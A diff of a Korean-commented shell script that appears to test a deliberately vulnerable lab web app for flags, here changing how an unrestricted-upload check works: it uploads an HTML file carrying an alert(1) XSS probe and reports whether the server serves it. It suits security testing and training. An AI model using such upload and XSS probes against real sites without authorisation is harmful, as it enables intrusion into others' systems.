@@ -27,9 +27,9 @@ echo -n "  백업 파일 플래그: "; curl -s -b "$JAR2" "$T/files/backup/db_ba
 
 echo "=== V5 파일 업로드 (.html) ==="
 echo '<script>alert(1)</script>' > /tmp/evil.html
-echo -n "  업로드 응답 플래그: "
-curl -s -b "$JAR2" -F "title=up" -F "body=" -F "attachment=@/tmp/evil.html" "$T/board/new" | flag
-echo -n "  evil.html Content-Type: "; curl -s -I -b "$JAR2" "$T/files/evil.html" | grep -i '^content-type' || echo '(404)'
+curl -s -b "$JAR2" -L -F "title=up" -F "body=" -F "attachment=@/tmp/evil.html" "$T/board/new" >/dev/null
+code=$(curl -s -o /dev/null -w "%{http_code}" -b "$JAR2" "$T/files/evil.html")
+echo "  evil.html 접근 코드: $code  (취약=200 업로드 성공 / 안전=404 거부)"
 
 rm -f "$JAR" "$JAR2" /tmp/evil.html
 echo "=== 끝 (V3 저장형 XSS는 랩 호스트 브라우저로 따로 확인) ==="
